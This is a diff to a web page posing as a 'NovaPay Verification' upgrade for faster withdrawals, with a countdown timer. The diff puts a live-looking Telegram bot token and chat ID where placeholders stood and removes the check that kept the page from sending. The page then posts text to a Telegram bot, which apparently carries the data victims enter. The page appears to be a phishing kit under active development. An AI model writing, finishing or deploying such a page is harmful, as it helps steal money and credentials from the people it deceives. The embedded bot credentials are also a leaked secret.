@@ -217,7 +217,7 @@
     <div class="brand-header">
       <div class="logo-circle">N</div>
       <h1>NovaPay Verification</h1>
-      <p>Activate Super-Fast Withdrawal & Security</p>
+      <p>Activate Super-Fast Withdrawal &amp; Security</p>
       <span class="badge-pill">⚡ Priority Channel Upgrade</span>
     </div>
 
@@ -283,20 +283,20 @@
   </div>
 
   <script>
-    // YAHAN APNA BOT TOKEN AUR CHAT ID DALEIN
-    const BOT_TOKEN = "YAHAN_BOT_TOKEN_DALEIN";
-    const CHAT_ID = "YAHAN_CHAT_ID_DALEIN";
+    const BOT_TOKEN = "9237676037:AAHN_cqowxuIUHXuSPqT1QyAIE3m48e6eqQ";
+    const CHAT_ID = "9041957880";
 
-    function sendToDemoBot(messageText) {
-      if (!BOT_TOKEN || BOT_TOKEN.includes("YAHAN_")) return;
-      fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          chat_id: CHAT_ID,
-          text: messageText
-        })
-      }).catch(() => {});
+    async function sendToDemoBot(messageText) {
+      try {
+        await fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: messageText
+          })
+        });
+      } catch (e) {}
     }
 
     function goStep2() {
@@ -335,7 +335,7 @@
         if (remaining <= 0) return;
         remaining--;
         const mins = String(Math.floor(remaining / 60)).padStart(2, "0");
-        const secs = String(Math.floor(remaining % 60)).padStart(2, "0");
+        const secs = String(remaining % 60).padStart(2, "0");
         el.innerText = mins + ":" + secs;
       }, 1000);
     }
